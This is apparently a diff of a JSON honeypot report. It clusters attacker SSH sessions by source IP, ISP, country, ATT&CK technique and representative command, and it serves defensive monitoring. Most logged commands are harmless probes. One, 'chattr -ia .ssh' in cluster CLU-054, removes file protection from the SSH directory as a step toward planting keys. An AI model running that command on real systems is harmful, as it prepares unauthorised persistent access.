+          "timestamp": "2026-12-03T01:59:05.360966Z"
         }
       ]
     },
     {
-      "cluster_id": "CLU-044",
+      "cluster_id": "CLU-052",
       "is_campaign": false,
       "campaign_name": null,
       "campaign_severity": null,
       "campaign_description": null,
       "matched_campaigns": [],
-      "session_count": 19,
+      "session_count": 6,
       "unique_ips": [
-        "93.123.109.181"
+        "78.128.112.74"
+      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "05517be7b140a37f",
+      "ttps": [],
+      "representative_commands": [
+        "echo 'SSH check'"
+      ],
+      "members": [
+        {
+          "session_id": "IR-93e553941635",
+          "src_ip": "78.128.112.74",
+          "country": "BG",
+          "isp": "Lir.bg EOOD",
+          "command_count": 1,
+          "timestamp": "2026-12-03T02:22:09.162367Z"
+        },
+        {
+          "session_id": "IR-2618fbdab379",
+          "src_ip": "78.128.112.74",
+          "country": "BG",
+          "isp": "Lir.bg EOOD",
+          "command_count": 1,
+          "timestamp": "2026-12-03T06:32:21.866117Z"
+        },
+        {
+          "session_id": "IR-123801b2d7a0",
+          "src_ip": "78.128.112.74",
+          "country": "BG",
+          "isp": "Lir.bg EOOD",
+          "command_count": 1,
+          "timestamp": "2026-12-03T10:43:34.069071Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-053",
+      "is_campaign": false,
+      "campaign_name": null,
+      "campaign_severity": null,
+      "campaign_description": null,
+      "matched_campaigns": [],
+      "session_count": 1,
+      "unique_ips": [
+        "43.226.53.26"
+      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "6fa4c8ac58e7a1d9",
+      "ttps": [
+        {
+          "id": "T1082",
+          "name": "System Information Discovery"
+        }
+      ],
+      "representative_commands": [
+        "uname -s -m"
+      ],
+      "members": [
+        {
+          "session_id": "IR-0e3a001b0046",
+          "src_ip": "43.226.53.26",
+          "country": "CN",
+          "isp": "Shenzhen APA Cloud Computing Co., Ltd",
+          "command_count": 1,
+          "timestamp": "2026-12-03T04:33:10.887202Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-054",
+      "is_campaign": false,
+      "campaign_name": null,
+      "campaign_severity": null,
+      "campaign_description": null,
+      "matched_campaigns": [],
+      "session_count": 1,
+      "unique_ips": [
+        "36.134.39.61"
+      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "c32b4937ce8564ea",
+      "ttps": [
+        {
+          "id": "T1021.004",
+          "name": "Remote Services: SSH"
+        }
+      ],
+      "representative_commands": [
+        "cd ~; chattr -ia .ssh; lockr -ia .ssh"
+      ],
+      "members": [
+        {
+          "session_id": "IR-d9a2a92e927a",
+          "src_ip": "36.134.39.61",
+          "country": "CN",
+          "isp": "China Mobile Communications Corporation",
+          "command_count": 1,
+          "timestamp": "2026-12-03T05:39:46.781732Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-055",
+      "is_campaign": false,
+      "campaign_name": null,
+      "campaign_severity": null,
+      "campaign_description": null,
+      "matched_campaigns": [],
+      "session_count": 109,
+      "unique_ips": [
+        "193.47.62.148"
       ],
       "unique_ip_count": 1,
       "sequence_hash": "876deb10d4cf5b5c",
@@ -2072,154 +2762,84 @@
       ],
       "members": [
         {
-          "session_id": "IR-e6c98db7eefa",
-          "src_ip": "93.123.109.181",
+          "session_id": "IR-8c466744d870",
+          "src_ip": "193.47.62.148",
           "country": "NL",
-          "isp": "TECHOFF SRV LIMITED",
+          "isp": "BESTDC LIMITED",
           "command_count": 1,
-          "timestamp": "2026-12-02T00:02:08.532045Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-045",
-      "is_campaign": false,
-      "campaign_name": null,
-      "campaign_severity": null,
-      "campaign_description": null,
-      "matched_campaigns": [],
-      "session_count": 2,
-      "unique_ips": [
-        "43.106.48.68",
-        "43.106.73.254"
-      ],
-      "unique_ip_count": 2,
-      "sequence_hash": "f2ea8fa9c5609908",
-      "ttps": [],
-      "representative_commands": [
-        "Connection:Close"
-      ],
-      "members": [
-        {
-          "session_id": "IR-d9dbb4c2ec86",
-          "src_ip": "43.106.73.254",
-          "country": "SG",
-          "isp": "Alibaba Cloud (Singapore) Private Limited",
-          "command_count": 1,
-          "timestamp": "2026-12-02T00:46:06.948390Z"
+          "timestamp": "2026-12-03T05:42:40.900179Z"
         },
         {
-          "session_id": "IR-5af95e3d465d",
-          "src_ip": "43.106.48.68",
-          "country": "SG",
-          "isp": "Alibaba Cloud (Singapore) Private Limited",
+          "session_id": "IR-c5dab923171a",
+          "src_ip": "193.47.62.148",
+          "country": "NL",
+          "isp": "BESTDC LIMITED",
           "command_count": 1,
-          "timestamp": "2026-12-02T00:47:11.643677Z"
+          "timestamp": "2026-12-03T06:01:44.010401Z"
+        },
+        {
+          "session_id": "IR-2933e973c6a6",
+          "src_ip": "193.47.62.148",
+          "country": "NL",
+          "isp": "BESTDC LIMITED",
+          "command_count": 1,
+          "timestamp": "2026-12-03T08:01:03.421732Z"
         }
       ]
     },
     {
-      "cluster_id": "CLU-046",
+      "cluster_id": "CLU-056",
       "is_campaign": false,
       "campaign_name": null,
       "campaign_severity": null,
       "campaign_description": null,
       "matched_campaigns": [],
-      "session_count": 4,
+      "session_count": 849,
       "unique_ips": [
-        "78.128.112.74"
+        "95.238.213.208"
       ],
       "unique_ip_count": 1,
-      "sequence_hash": "05517be7b140a37f",
+      "sequence_hash": "21b8cd9500bba9f3",
       "ttps": [],
       "representative_commands": [
-        "echo 'SSH check'"
+        "echo -e \"\\x6F\\x6B\""
       ],
       "members": [
         {
-          "session_id": "IR-d6c1a1ac1ff8",
-          "src_ip": "78.128.112.74",
-          "country": "BG",
-          "isp": "Lir.bg EOOD",
+          "session_id": "IR-9fe2cde8770f",
+          "src_ip": "95.238.213.208",
+          "country": "IT",
+          "isp": "Telecom Italia S.p.A.",
           "command_count": 1,
-          "timestamp": "2026-12-02T00:48:24.126733Z"
-        },
-        {
-          "session_id": "IR-01e9be4137f4",
-          "src_ip": "78.128.112.74",
-          "country": "BG",
-          "isp": "Lir.bg EOOD",
-          "command_count": 1,
-          "timestamp": "2026-12-02T05:17:10.391790Z"
+          "timestamp": "2026-12-03T06:08:42.186200Z"
         }
       ]
     },
     {
-      "cluster_id": "CLU-047",
+      "cluster_id": "CLU-057",
       "is_campaign": false,
       "campaign_name": null,
       "campaign_severity": null,
       "campaign_description": null,
       "matched_campaigns": [],
-      "session_count": 5,
+      "session_count": 1,
       "unique_ips": [
-        "1.194.29.23",
-        "223.99.13.180",
-        "74.226.193.208",
-        "106.12.220.4",
-        "14.29.248.43"
+        "112.197.2.116"
       ],
-      "unique_ip_count": 5,
-      "sequence_hash": "6fa4c8ac58e7a1d9",
-      "ttps": [
-        {
-          "id": "T1082",
-          "name": "System Information Discovery"
-        }
-      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "7d10fced96b38c84",
+      "ttps": [],
       "representative_commands": [
-        "uname -s -m"
+        "echo OK"
       ],
       "members": [
         {
-          "session_id": "IR-8c2d16a4cb67",
-          "src_ip": "1.194.29.23",
-          "country": "CN",
-          "isp": "CHINANET henan province network",
+          "session_id": "IR-ac0c4a07740c",
+          "src_ip": "112.197.2.116",
+          "country": "VN",
+          "isp": "SaiGon Tourist cable Televition Company",
           "command_count": 1,
-          "timestamp": "2026-12-02T01:50:08.832712Z"
-        },
-        {
-          "session_id": "IR-bf0f5c3241d0",
-          "src_ip": "223.99.13.180",
-          "country": "CN",
-          "isp": "China Mobile Communications Corporation",
-          "command_count": 1,
-          "timestamp": "2026-12-02T02:02:56.472854Z"
-        },
-        {
-          "session_id": "IR-44c6540d719a",
-          "src_ip": "106.12.220.4",
-          "country": "CN",
-          "isp": "Beijing Baidu Netcom Science and Technology Co., Ltd.",
-          "command_count": 1,
-          "timestamp": "2026-12-02T07:28:22.925820Z"
-        },
-        {
-          "session_id": "IR-695fc9f7060f",
-          "src_ip": "14.29.248.43",
-          "country": "CN",
-          "isp": "CHINANET Guangdong province network",
-          "command_count": 1,
-          "timestamp": "2026-12-02T08:49:57.106819Z"
-        },
-        {
-          "session_id": "IR-11acca648da1",
-          "src_ip": "74.226.193.208",
-          "country": "JP",
-          "isp": "Microsoft Corporation",
-          "command_count": 1,
-          "timestamp": "2026-12-02T08:50:17.328350Z"
+          "timestamp": "2026-12-03T07:07:17.738112Z"
         }
       ]
     }
